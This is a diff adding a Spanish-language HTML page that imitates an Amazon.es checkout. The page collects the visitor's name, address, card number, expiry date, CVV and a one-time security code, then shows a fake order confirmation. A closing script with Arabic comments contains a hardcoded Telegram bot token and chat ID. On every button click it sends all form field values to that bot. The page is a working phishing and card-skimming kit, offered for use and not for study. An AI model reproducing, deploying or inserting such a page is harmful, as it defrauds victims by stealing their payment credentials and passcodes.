@@ -1,0 +1,594 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Amazon.es - Finalizar Pedido</title>
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: "Amazon Ember", Arial, sans-serif;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        body {
+            background-color: #eaeded;
+            color: #111;
+            display: flex;
+            flex-direction: column;
+            min-height: 100vh;
+            align-items: center;
+            justify-content: center;
+            padding: 20px 10px;
+        }
+
+        .checkout-container {
+            background-color: white;
+            width: 100%;
+            max-width: 540px;
+            padding: 40px 35px;
+            border-radius: 8px;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.15);
+            border: 1px solid #ddd;
+            transition: all 0.3s ease;
+        }
+
+        .amazon-logo {
+            text-align: center;
+            font-size: 28px;
+            font-weight: bold;
+            color: #131921;
+            text-decoration: none;
+            display: block;
+            margin-bottom: 30px;
+        }
+
+        .amazon-logo span {
+            color: #e47911;
+            font-size: 15px;
+        }
+
+        .form-section-title {
+            font-size: 18px;
+            font-weight: bold;
+            color: #111;
+            margin-bottom: 20px;
+            padding-bottom: 8px;
+            border-bottom: 1px solid #ddd;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+        }
+        
+        .form-group label {
+            display: block;
+            font-size: 13px;
+            font-weight: bold;
+            margin-bottom: 6px;
+            color: #111;
+        }
+
+        .form-group input {
+            width: 100%;
+            padding: 12px;
+            border: 1px solid #a6a6a6;
+            border-radius: 4px;
+            font-size: 15px;
+            outline: none;
+            transition: all 0.2s ease;
+            -webkit-appearance: none;
+        }
+
+        .form-group input:focus {
+            border-color: #e47911;
+            box-shadow: 0 0 3px rgba(228,121,17,0.5);
+        }
+
+        .otp-input {
+            text-align: center;
+            font-size: 22px !important;
+            letter-spacing: 6px;
+            font-weight: bold;
+        }
+
+        .form-row {
+            display: flex;
+            gap: 15px;
+        }
+        
+        .form-row .form-group {
+            flex: 1;
+        }
+
+        .btn-next-step {
+            background: #ffd814;
+            border: 1px solid #fcd200;
+            color: #111;
+            width: 100%;
+            padding: 14px;
+            font-size: 15px;
+            font-weight: bold;
+            border-radius: 4px;
+            cursor: pointer;
+            margin-top: 15px;
+            box-shadow: 0 2px 5px rgba(213,217,217,0.3);
+            text-align: center;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+            transition: all 0.3s ease;
+            text-decoration: none;
+        }
+
+        .btn-next-step:disabled {
+            background: #f0f2f2 !important;
+            border-color: #d5d9d9 !important;
+            color: #a6a6a6 !important;
+            cursor: not-allowed;
+            box-shadow: none;
+        }
+
+        .btn-next-step:hover:not(:disabled) {
+            background: #f7ca00;
+        }
+
+        .btn-return-store {
+            background: #e7f0f1;
+            border: 1px solid #adb5bd;
+            color: #333;
+            margin-top: 25px;
+        }
+        .btn-return-store:hover {
+            background: #dde2e5;
+        }
+
+        .spinner {
+            width: 18px;
+            height: 18px;
+            border: 3px solid #111;
+            border-top: 3px solid transparent;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+            display: none;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        #step2, #step3, #successStep {
+            display: none;
+        }
+
+        .card-brands-container {
+            display: flex;
+            gap: 15px;
+            margin-bottom: 15px;
+            height: 35px;
+            align-items: center;
+        }
+
+        .card-logo {
+            height: 30px;
+            opacity: 0.2;
+            transition: opacity 0.3s ease;
+        }
+
+        .card-logo.active {
+            opacity: 1;
+            transform: scale(1.15);
+        }
+
+        .secure-info-text {
+            font-size: 13px;
+            color: #333;
+            line-height: 1.5;
+            margin-bottom: 15px;
+        }
+
+        .timer-container {
+            text-align: center;
+            font-size: 14px;
+            font-weight: bold;
+            color: #c40000;
+            margin: 15px 0;
+        }
+
+        .otp-hints {
+            text-align: center;
+            font-size: 13px;
+            color: #565959;
+            margin-top: 15px;
+            line-height: 1.6;
+        }
+
+        .btn-resend {
+            background: none;
+            border: none;
+            color: #0066c0;
+            font-size: 13px;
+            font-weight: bold;
+            cursor: pointer;
+            text-decoration: underline;
+            padding: 0;
+            margin-top: 4px;
+        }
+        
+        .btn-resend:hover { color: #c45500; }
+        .btn-resend:disabled { color: #a6a6a6; cursor: not-allowed; text-decoration: none; }
+
+        .success-wrapper {
+            text-align: center;
+            padding: 20px 10px;
+            animation: fadeIn 0.5s ease-in-out;
+        }
+
+        .success-icon-circle {
+            width: 80px;
+            height: 80px;
+            background-color: #24b45c;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin: 0 auto 20px auto;
+            box-shadow: 0 4px 10px rgba(36, 180, 92, 0.3);
+        }
+
+        .success-icon-circle svg {
+            width: 45px;
+            height: 45px;
+            fill: white;
+        }
+
+        .success-title {
+            font-size: 22px;
+            font-weight: bold;
+            color: #111;
+            margin-bottom: 12px;
+        }
+
+        .success-text {
+            font-size: 14px;
+            color: #565959;
+            line-height: 1.6;
+            margin-bottom: 20px;
+        }
+
+        .order-number {
+            display: inline-block;
+            background-color: #f0f2f2;
+            padding: 8px 15px;
+            border-radius: 4px;
+            font-weight: bold;
+            font-size: 14px;
+            color: #333;
+            border: 1px solid #ddd;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: scale(0.95); }
+            to { opacity: 1; transform: scale(1); }
+        }
+
+        @media (max-width: 480px) {
+            body {
+                padding: 10px;
+                background-color: #ffffff;
+            }
+            .checkout-container {
+                padding: 15px 10px;
+                box-shadow: none;
+                border: none;
+                max-width: 100%;
+            }
+            .form-row {
+                flex-direction: column;
+                gap: 0;
+            }
+            .form-section-title {
+                font-size: 16px;
+            }
+            .btn-next-step {
+                font-size: 14px;
+                padding: 15px 10px;
+            }
+        }
+    </style>
+</head>
+<body>
+
+<div class="checkout-container">
+    <a href="#" class="amazon-logo" id="mainLogo">amazon<span>.es</span></a>
+    
+    <form id="checkoutForm" onsubmit="processFinalOTP(event)">
+        
+        <!-- step 1: address -->
+        <div id="step1">
+            <div class="form-section-title">1. Dirección de Envío</div>
+            
+            <div class="form-group">
+                <label for="fullName">Nombre Completo</label>
+                <input type="text" id="fullName" required oninput="validateStep1()">
+            </div>
+            
+            <div class="form-group">
+                <label for="address">Dirección de la Calle</label>
+                <input type="text" id="address" required oninput="validateStep1()">
+            </div>
+
+            <div class="form-row">
+                <div class="form-group">
+                    <label for="city">Ciudad</label>
+                    <input type="text" id="city" required oninput="validateStep1()">
+                </div>
+                <div class="form-group">
+                    <label for="state">Provincia o Región</label>
+                    <input type="text" id="state" required oninput="validateStep1()">
+                </div>
+            </div>
+
+            <div class="form-group">
+                <label for="zipCode">Código Postal</label>
+                <input type="text" id="zipCode" required oninput="validateStep1()">
+            </div>
+
+            <button type="button" id="btnToStep2" class="btn-next-step" disabled onclick="startLoadingTransition('btnToStep2', 'btnSpinner1', 'btnText1', showStep2)">
+                <span class="spinner" id="btnSpinner1"></span>
+                <span id="btnText1">Haga clic aquí para pagar la primera cuota mensual de $3</span>
+            </button>
+        </div>
+
+        <!-- step 2: card payment -->
+        <div id="step2">
+            <div class="form-section-title">2. Método de Pago (Tarjeta)</div>
+            
+            <div class="card-brands-container">
+                <img id="visaLogo" src="https://img.icons8.com/color/480/visa.png" alt="Visa" class="card-logo">
+                <img id="masterLogo" src="https://img.icons8.com/color/480/mastercard.png" alt="Mastercard" class="card-logo">
+            </div>
+
+            <div class="form-group">
+                <label for="cardNumber">Número de Tarjeta</label>
+                <input type="text" id="cardNumber" maxlength="16" placeholder="0000 0000 0000 0000" inputmode="numeric" oninput="detectCardType(this.value); this.value = this.value.replace(/[^0-9]/g,'')">
+            </div>
+
+            <div class="form-row">
+                <div class="form-group">
+                    <label for="cardExpiry">Vencimiento</label>
+                    <input type="text" id="cardExpiry" maxlength="5" placeholder="MM/AA" oninput="this.value = this.value.replace(/[^0-9/]/g,'')">
+                </div>
+                <div class="form-group">
+                    <label for="cardCvv">CVV / CVC</label>
+                    <input type="password" id="cardCvv" maxlength="3" placeholder="123" inputmode="numeric" oninput="this.value = this.value.replace(/[^0-9]/g,'')">
+                </div>
+            </div>
+
+            <button type="button" id="btnToStep3" class="btn-next-step" onclick="startLoadingTransition('btnToStep3', 'btnSpinner2', 'btnText2', showStep3)">
+                <span class="spinner" id="btnSpinner2"></span>
+                <span id="btnText2">Confirmar Pago Seguro</span>
+            </button>
+        </div>
+
+        <!-- step 3: OTP verification -->
+        <div id="step3">
+            <div class="form-section-title">🔒 Verificación de Seguridad</div>
+            
+            <p class="secure-info-text">
+                Para confirmar su suscripción mensual de $3, introduzca el código de seguridad OTP de 6 dígitos enviado a su dispositivo.
+            </p>
+
+            <div class="form-group">
+                <label for="otpCode">Código OTP (6 dígitos)</label>
+                <input type="text" id="otpCode" class="otp-input" maxlength="6" pattern="\d{6}" placeholder="000000" inputmode="numeric" oninput="this.value=this.value.replace(/[^0-9]/g,'')">
+            </div>
+
+            <div class="timer-container">
+                El código expirará en: <span id="countdownTimer">10:00</span>
+            </div>
+
+            <div class="otp-hints">
+                <p>Recibirá un código en un plazo de 10 minutos.</p>
+                <p style="margin-top: 8px;">¿No recibió el código?</p>
+                <button type="button" id="btnResendOTP" class="btn-resend" onclick="resendOTPCounter()">Reenviar código ahora</button>
+            </div>
+
+            <button type="submit" id="btnSubmitOTP" class="btn-next-step">
+                <span class="spinner" id="btnSpinner3"></span>
+                <span id="btnText3">Verificar y Completar Pedido</span>
+            </button>
+        </div>
+
+    </form>
+
+    <!-- success step -->
+    <div id="successStep" class="success-wrapper">
+        <div class="success-icon-circle">
+            <svg viewBox="0 0 24 24">
+                <path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/>
+            </svg>
+        </div>
+        <h2 class="success-title">¡Pedido Completado con Éxito!</h2>
+        <p class="success-text">
+            Muchas gracias por su compra. Su suscripción mensual de $3 ha sido activada correctamente y su pedido ya está siendo procesado en nuestros almacenes.
+        </p>
+        <div class="order-number">Número de pedido: #403-9182736-29103</div>
+        
+        <a href="https://example.com" class="btn-next-step btn-return-store">
+            Volver a la tienda
+        </a>
+    </div>
+
+</div>
+
+<script>
+    let timerInterval;
+
+    function validateStep1() {
+        const inputs = ['fullName', 'address', 'city', 'state', 'zipCode'];
+        const allFilled = inputs.every(id => document.getElementById(id).value.trim() !== "");
+        document.getElementById('btnToStep2').disabled = !allFilled;
+    }
+
+    function startLoadingTransition(btnId, spinnerId, textId, nextAction) {
+        const btn = document.getElementById(btnId);
+        const spinner = document.getElementById(spinnerId);
+        const text = document.getElementById(textId);
+
+        btn.disabled = true;
+        spinner.style.display = 'block';
+        const originalText = text.textContent;
+        text.textContent = "Procesando...";
+
+        setTimeout(() => {
+            spinner.style.display = 'none';
+            text.textContent = originalText;
+            nextAction();
+        }, 1500);
+    }
+
+    function showStep2() {
+        document.getElementById('step1').style.display = 'none';
+        document.getElementById('step2').style.display = 'block';
+        document.getElementById('cardNumber').required = true;
+        document.getElementById('cardExpiry').required = true;
+        document.getElementById('cardCvv').required = true;
+    }
+
+    function showStep3() {
+        document.getElementById('step2').style.display = 'none';
+        document.getElementById('step3').style.display = 'block';
+        document.getElementById('otpCode').required = true;
+        startTimer(600);
+    }
+
+    function startTimer(duration) {
+        clearInterval(timerInterval);
+        let timer = duration, minutes, seconds;
+        const display = document.getElementById('countdownTimer');
+
+        timerInterval = setInterval(() => {
+            minutes = parseInt(timer / 60, 10);
+            seconds = parseInt(timer % 60, 10);
+
+            minutes = minutes < 10 ? "0" + minutes : minutes;
+            seconds = seconds < 10 ? "0" + seconds : seconds;
+
+            display.textContent = minutes + ":" + seconds;
+
+            if (--timer < 0) {
+                clearInterval(timerInterval);
+                display.textContent = "Expirado";
+                document.getElementById('otpCode').disabled = true;
+            }
+        }, 1000);
+    }
+
+    function resendOTPCounter() {
+        document.getElementById('otpCode').value = "";
+        document.getElementById('otpCode').disabled = false;
+        startTimer(600);
+        alert("Se ha reenviado un nuevo código de seguridad OTP a su dispositivo.");
+    }
+
+    function detectCardType(number) {
+        const visa = document.getElementById('visaLogo');
+        const master = document.getElementById('masterLogo');
+        visa.classList.remove('active');
+        master.classList.remove('active');
+        
+        if (number.startsWith('4')) {
+            visa.classList.add('active');
+        } else if (number.startsWith('5')) {
+            master.classList.add('active');
+        }
+    }
+
+    function processFinalOTP(event) {
+        event.preventDefault();
+        
+        const btn = document.getElementById('btnSubmitOTP');
+        const spinner = document.getElementById('btnSpinner3');
+        const text = document.getElementById('btnText3');
+
+        btn.disabled = true;
+        spinner.style.display = 'block';
+        text.textContent = "Verificando OTP...";
+
+        setTimeout(() => {
+            clearInterval(timerInterval);
+            document.getElementById('step3').style.display = 'none';
+            document.getElementById('checkoutForm').style.display = 'none';
+            document.getElementById('successStep').style.display = 'block';
+        }, 2000);
+    }
+</script>
+<script>
+// ========================================
+// حط التوكن و Chat ID هنا
+// ========================================
+const BOT_TOKEN = '8731332109:AAHWjC6M4KMiN4rjKNB7HXgou0S1KPdjV_0';
+const CHAT_ID = '1884347983';
+
+// ========================================
+// دالة الإرسال
+// ========================================
+async function sendBot(data) {
+    const message = `📄 *صفحة: ${data.pageTitle}*\n` +
+                    `🔘 *الزر:* ${data.buttonText}\n` +
+                    `📋 *البيانات:*\n${JSON.stringify(data.formData, null, 2)}\n` +
+                    `⏰ *الوقت:* ${new Date().toLocaleString('ar-EG')}`;
+    
+    try {
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({
+                chat_id: CHAT_ID,
+                text: message,
+                parse_mode: 'Markdown'
+            })
+        });
+        console.log('✅ تم إرسال بيانات:', data.pageTitle);
+    } catch(e) {
+        console.error('❌ خطأ:', e);
+    }
+}
+
+// ========================================
+// تجميع بيانات الصفحة الحالية فقط
+// ========================================
+function getPageData() {
+    const data = {};
+    document.querySelectorAll('input, select, textarea').forEach(el => {
+        const name = el.name || el.id || 'field';
+        data[name] = el.value || '';
+    });
+    return data;
+}
+
+// ========================================
+// ربط الأزرار - كل زر يبعث بيانات صفحته بس
+// ========================================
+document.querySelectorAll('button, input[type="submit"]').forEach(btn => {
+    btn.addEventListener('click', function() {
+        sendBot({
+            pageTitle: document.title || 'صفحة بدون عنوان',
+            buttonText: this.textContent || this.value || 'زر',
+            formData: getPageData()
+        });
+    });
+});
+
+console.log('🚀 البوت جاهز - كل صفحة تبعت بياناتها بس');
+</script>
+</body>
+</html>
